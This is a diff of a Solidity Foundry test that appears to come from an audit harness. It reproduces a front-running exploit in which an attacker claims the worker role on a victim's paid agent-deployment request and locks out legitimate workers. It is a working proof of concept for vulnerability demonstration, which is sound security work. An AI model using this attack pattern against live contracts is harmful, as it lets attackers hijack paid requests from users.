@@ -1,77 +1,67 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 import "../MockERC20.sol";
 
 contract Exploit_213_L01_r1 is ExhibitHarness {
-    address internal victim;
-    address internal attacker;
-    address internal worker1;
-    address internal worker2;
+    address internal constant VICTIM = address(0xBEEF);
+    address internal constant WORKER = address(0xCAFE);
+    address internal constant ATTACKER = address(0xA11CE2);
 
-    function exploit() internal override {
-        _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
-
-        victim = vm.addr(0xB0B);
-        attacker = vm.addr(0xA11CE);
-        worker1 = vm.addr(0x1111);
-        worker2 = vm.addr(0x2222);
-
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
-
-        _setupPayment();
-
-        // Request 1: a legitimate worker claims the request successfully (probe before).
-        bytes32 req1 = _createAgent(victim, bytes32(uint256(1)));
-        vm.startPrank(worker1);
-        bool okBefore = _probe(
-            "workerClaim",
-            address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (bytes32(uint256(1)), req1))
-        );
-        vm.stopPrank();
-
-        // Request 2: victim pays the fee, attacker front-runs and steals the worker slot.
-        bytes32 req2 = _createAgent(victim, bytes32(uint256(2)));
-        vm.prank(attacker);
-        blueprint.submitDeploymentRequest(bytes32(uint256(2)), req2);
-
-        // A fresh legitimate worker can no longer claim the victim's request (probe after).
-        vm.startPrank(worker2);
-        bool okAfter = _probe(
-            "workerClaim",
-            address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (bytes32(uint256(2)), req2))
-        );
-        vm.stopPrank();
-
-        assertTrue(okBefore, "legit worker could not claim before attack");
-        assertFalse(okAfter, "legit worker claimed after attacker");
-
-        (, address assignedWorker) = blueprint.requestDeploymentStatus(req2);
-        assertEq(assignedWorker, attacker, "attacker did not become assigned worker");
-        assertEq(mockToken.balanceOf(victim), 800e18, "victim fee was not paid");
-    }
-
-    function _setupPayment() private {
+    function _setupToken() private {
         blueprint.addPaymentAddress(address(mockToken));
         blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-        mockToken.mint(victim, 1000e18);
-        vm.prank(victim);
+        mockToken.mint(VICTIM, 1000e18);
+        vm.prank(VICTIM);
         mockToken.approve(address(blueprint), type(uint256).max);
     }
 
-    function _createAgent(address user, bytes32 pid) private returns (bytes32 reqId) {
-        vm.prank(user);
-        reqId = blueprint.createAgentWithToken(
+    function _createRequest(bytes32 pid) private returns (bytes32 rid) {
+        vm.prank(VICTIM);
+        rid = blueprint.createAgentWithToken(
             pid,
             "base64Proposal",
             address(0),
             "https://server.example",
             address(mockToken)
         );
+    }
+
+    function exploit() internal override {
+        _impact("token_decimals", 18);
+        _impact("cond_front_run", 1);
+
+        _victim(VICTIM);
+        _attacker(ATTACKER);
+        _protocol(address(blueprint));
+
+        _setupToken();
+
+        bytes4 sel = bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)"));
+
+        // Baseline: a legitimate worker can pick up a fresh request.
+        bytes32 pidA = keccak256("project-A");
+        bytes32 ridA = _createRequest(pidA);
+        bytes memory dataA = abi.encodeWithSelector(sel, pidA, ridA);
+
+        vm.prank(WORKER);
+        bool okBefore = _probe("workerPickup", address(blueprint), dataA);
+        assertTrue(okBefore, "baseline worker pickup failed");
+
+        // Victim creates a second paid request; attacker claims worker role first.
+        bytes32 pidB = keccak256("project-B");
+        bytes32 ridB = _createRequest(pidB);
+        bytes memory attackData = abi.encodeWithSelector(sel, pidB, ridB);
+
+        vm.prank(ATTACKER);
+        (bool attackOk,) = address(blueprint).call(attackData);
+        assertTrue(attackOk, "attacker could not claim worker role");
+
+        // Legitimate worker can no longer pick up the fresh request.
+        bytes memory dataB = abi.encodeWithSelector(sel, pidB, ridB);
+        vm.prank(WORKER);
+        bool okAfter = _probe("workerPickup", address(blueprint), dataB);
+        assertFalse(okAfter, "worker pickup was not blocked");
     }
 }
